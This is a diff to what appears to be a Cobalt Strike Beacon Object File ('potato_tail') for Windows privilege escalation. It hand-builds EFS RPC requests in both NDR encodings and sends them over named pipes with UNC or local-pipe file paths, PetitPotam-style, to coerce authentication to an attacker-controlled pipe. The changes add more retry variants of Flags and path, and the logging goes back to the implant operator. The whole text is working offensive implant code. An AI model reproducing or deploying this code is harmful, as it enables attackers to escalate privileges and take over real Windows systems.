@@ -183,11 +183,15 @@ static BOOL TriggerEfs(void)
         /* syntaxMode: 0=只 NDR32，1=只 NDR64，2=NDR32+NDR64（NDR32 在前） */
         for (int sm = 0; sm < 3; sm++) {
             int pipeUsable = 1;
-            for (int attempt = 0; attempt < 3; attempt++) {
+            for (int attempt = 0; attempt < 6; attempt++) {
                 if (!pipeUsable)
                     break;
 
-                unsigned short opnum = (attempt == 2) ? 4 : 0;
+                int kind = attempt % 3;            /* 0=opnum0+Flags0  1=opnum0+Flags1  2=opnum4 */
+                unsigned short opnum = (kind == 2) ? 4 : 0;
+                int flagsVal = (kind == 1) ? 1 : 0;
+                const char* fpath = (attempt < 3) ? unc : g_pipeName;
+                int fchars = 0; while (fpath[fchars]) fchars++;
                 HANDLE h = KERNEL32$CreateFileA(kPipes[pi], GENERIC_READ | GENERIC_WRITE, 0, NULL,
                                                 OPEN_EXISTING, 0, NULL);
                 if (h == INVALID_HANDLE_VALUE) {
@@ -283,24 +287,24 @@ static BOOL TriggerEfs(void)
                     /* NDR32：4 字节指针/计数 */
                     if (opnum == 0) { Put32(req + s, 0x00020000); s += 4; }   /* [out] hContext 指针 */
                     Put32(req + s, 0x00020000); s += 4;      /* FileName 指针 */
-                    Put32(req + s, (unsigned int)(uncChars + 1)); s += 4;   /* max_count */
+                    Put32(req + s, (unsigned int)(fchars + 1)); s += 4;   /* max_count */
                     Put32(req + s, 0); s += 4;                              /* offset */
-                    Put32(req + s, (unsigned int)uncChars); s += 4;         /* actual_count */
-                    for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
+                    Put32(req + s, (unsigned int)fchars); s += 4;         /* actual_count */
+                    for (int k = 0; k < fchars; k++) { req[s++] = (BYTE)fpath[k]; req[s++] = 0; }
                     req[s++] = 0; req[s++] = 0;
                     while ((s - stubStart) & 3) req[s++] = 0;
-                    if (opnum == 0) { Put32(req + s, (attempt == 0) ? 0u : 1u); s += 4; }   /* Flags: att0=0, att1=1 */
+                    if (opnum == 0) { Put32(req + s, (unsigned int)flagsVal); s += 4; }   /* Flags */
                 } else {
                     /* NDR64：8 字节指针，一致性数组的头也是 8 字节 */
                     if (opnum == 0) { Put64(req + s, 0x20000ull); s += 8; }   /* [out] hContext */
                     Put64(req + s, 0x20000ull); s += 8;      /* FileName 指针 */
-                    Put64(req + s, (unsigned long long)(uncChars + 1)); s += 8;
+                    Put64(req + s, (unsigned long long)(fchars + 1)); s += 8;
                     Put64(req + s, 0); s += 8;
-                    Put64(req + s, (unsigned long long)uncChars); s += 8;
-                    for (int k = 0; k < uncChars; k++) { req[s++] = (BYTE)unc[k]; req[s++] = 0; }
+                    Put64(req + s, (unsigned long long)fchars); s += 8;
+                    for (int k = 0; k < fchars; k++) { req[s++] = (BYTE)fpath[k]; req[s++] = 0; }
                     req[s++] = 0; req[s++] = 0;
                     while ((s - stubStart) & 7) req[s++] = 0;
-                    if (opnum == 0) { Put32(req + s, (attempt == 0) ? 0u : 1u); s += 4; }   /* Flags: att0=0, att1=1 */
+                    if (opnum == 0) { Put32(req + s, (unsigned int)flagsVal); s += 4; }   /* Flags */
                 }
 
                 int stubLen = s - stubStart;
@@ -329,9 +333,9 @@ static BOOL TriggerEfs(void)
                                | ((unsigned int)resp[26] << 16) | ((unsigned int)resp[27] << 24);
                     }
                     BeaconPrintf(CALLBACK_OUTPUT,
-                                 "efs: %s sm=%d enc=%s opnum=%u attempt=%d ptype=%u status=0x%08x\n",
+                                 "efs: %s sm=%d enc=%s opnum=%u kind=%d path=%s ptype=%u status=0x%08x\n",
                                  kPipes[pi], sm, useNdr64 ? "NDR64" : "NDR32",
-                                 (unsigned)opnum, attempt, ptype, status);
+                                 (unsigned)opnum, kind, (attempt < 3) ? "unc" : "dev", ptype, status);
                 } else {
                     BeaconPrintf(CALLBACK_OUTPUT, "efs: %s sm=%d opnum=%u attempt=%d sent (no response)\n",
                                  kPipes[pi], sm, (unsigned)opnum, attempt);
@@ -454,7 +458,7 @@ void go(char* args, int len)
     char* cmdW = BeaconDataExtract(&parser, &cmdLen);   // UTF-16 命令行
     wchar_t* cmd = (wchar_t*)cmdW;
 
-    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-remote");
+    BeaconPrintf(CALLBACK_OUTPUT, "potato_tail: mode=%d admin=%d build=%s\n", mode, BeaconIsAdmin(), "efs-paths");
 
     BuildPipeName();
     BeaconPrintf(CALLBACK_OUTPUT, "pipe: %s\n", g_pipeName);
